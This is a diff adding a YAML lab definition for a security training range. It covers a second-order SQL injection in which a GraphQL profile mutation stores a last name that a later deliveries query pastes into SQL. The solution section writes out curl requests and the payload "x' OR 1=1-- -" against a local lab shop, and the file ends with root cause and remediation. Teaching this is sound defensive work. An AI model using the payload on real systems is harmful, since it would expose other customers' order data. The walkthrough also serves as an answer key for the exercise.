@@ -1,0 +1,100 @@
+# GQL-05 — Profile names and deliveries
+# Lab data for SQLi Range. The academy and the shop load the catalogue from these files; validators,
+# exploits and the vulnerable/secure implementations stay in services/nexamart.
+# Text fields may contain authored HTML. Placeholders filled per instance: {collab}, {marker},
+# {threshold}, {cap}.
+id: GQL-05
+order: 45
+title: Profile names and deliveries
+category: graphql-api
+technique: second
+api: graphql
+difficulty: Intermediate
+engine: mysql
+optional: false
+cwe:
+- CWE-89
+summary: A mutation's input object stores a name; a field resolver later uses it in SQL.
+scenario: The <code>updateProfile</code> mutation takes a <code>ProfileInput</code> object and saves the names with bound
+  parameters. The <code>deliveries</code> field of <code>me</code> lists orders addressed to the customer's name, and builds
+  that query from the stored first and last name.
+objective: Make the deliveries field return orders of at least five other customers.
+application:
+  feature: graphql.deliveries
+  feature_name: NexaMart Next GraphQL updateProfile and me.deliveries
+  route: POST /graphql (me { deliveries })
+  parameter: lastName (stored by the updateProfile mutation)
+  query_context: Stored names in WHERE o.ship_name = 'first last' (second order)
+  verbose_errors: false
+  entry_point: /graphql
+completion:
+  validator: multi_customer_rows
+  condition: The deliveries field returned orders that belong to at least five other customers.
+  evidence: The order numbers in the result rows are looked up and their owners counted.
+prerequisites:
+- curl, or the shop's query explorer at <code>/next/explorer</code>.
+- SEC-02 helps.
+learning_objectives:
+- Write mutations with input objects and variables.
+- Store a payload through one operation and trigger it through another.
+accounts:
+- username: casey.morgan
+  password: NexaShop!24
+  role: Customer
+  you: true
+hints:
+- Sign in as <code>casey.morgan</code>. <code>me { deliveries { shipName } }</code> shows what is matched.
+- '<code>updateProfile(input: {lastName: …})</code> stores the name safely. Where is it read again?'
+- The deliveries query compares <code>ship_name</code> with your first and last name joined by a space.
+solution:
+  walkthrough:
+  - text: 'Launch the lab and copy the shop tab''s <code>nexamart_session</code> cookie. Every request below sends it: without
+      it the API answers from the live store, not your lab. (If you sign in later, copy the cookie again: signing in changes
+      it.)'
+    code: |-
+      SHOP=http://127.0.0.1:8380
+      C='nexamart_session=<your cookie value>'
+  - text: 'Sign in as <code>casey.morgan</code> / <code>NexaShop!24</code> in the launched tab and copy the cookie again.
+      Your deliveries:'
+    code: |-
+      curl -s -b "$C" -H 'Content-Type: application/json' --data-binary @- "$SHOP/graphql" <<'JSON'
+      {"query": "{ me { firstName lastName deliveries { orderNumber shipName } } }"}
+      JSON
+  - text: 'Store a last name that closes the string and makes the condition always true:'
+    code: |-
+      curl -s -b "$C" -H 'Content-Type: application/json' --data-binary @- "$SHOP/graphql" <<'JSON'
+      {"query": "mutation($i: ProfileInput!) { updateProfile(input: $i) { firstName lastName } }",
+       "variables": {"i": {"lastName": "x' OR 1=1-- -"}}}
+      JSON
+  - text: 'Ask for the deliveries again:'
+    code: |-
+      curl -s -b "$C" -H 'Content-Type: application/json' --data-binary @- "$SHOP/graphql" <<'JSON'
+      {"query": "{ me { deliveries { orderNumber shipName city } } }"}
+      JSON
+  - text: Orders addressed to many different customers come back. Solved. (Set your last name back to <code>Morgan</code>
+      afterwards if you like.)
+source_to_sink:
+- 'Source: lastName (ProfileInput of the updateProfile mutation) — sent to POST /graphql (updateProfile, then me { deliveries
+  }).'
+- 'Feature: NexaMart Next GraphQL updateProfile and me.deliveries.'
+- updateProfile stores the names with bound parameters; the deliveries resolver reads them back.
+- While this lab runs in vulnerable mode the resolver dispatches to deliveries() in vulnerable/api_graphql.py; otherwise
+  the parameterised deliveries() in repositories/api.py runs.
+- 'Sink: the value is concatenated into the SQL text (Stored names in WHERE o.ship_name = ''first last'') and executed by
+  Database.raw() on MySQL 8, as this lab''s own least-privilege account.'
+- 'Observed: The deliveries field returned orders that belong to at least five other customers.'
+root_cause: Data read back from the database was treated as trusted and pasted into a new statement. Saving it safely did
+  not make it safe to use in SQL later.
+remediation: 'Bind the stored name as a parameter in the deliveries query, as deliveries() in repositories/api.py does;
+  better, match deliveries by customer id, not by name. Defence in depth: a least-privilege database account per application,
+  statement timeouts and generic error messages.'
+reset:
+  procedure: drops this lab's database and its database account, clones a fresh copy from the MySQL 8 template, creates
+    a new least-privilege account and writes newly randomised secrets. The instance's generation number goes up, so any
+    shop session still bound to the old instance is signed out. Your progress record (solved before, hints, solution viewed)
+    is kept.
+code:
+  vulnerability: NXV-GQL-05
+  vulnerable: nexamart.storefront.vulnerable.api_graphql.deliveries
+  secure: nexamart.storefront.repositories.api.deliveries
+regression_test: tests/test_labs.py::x_gql05
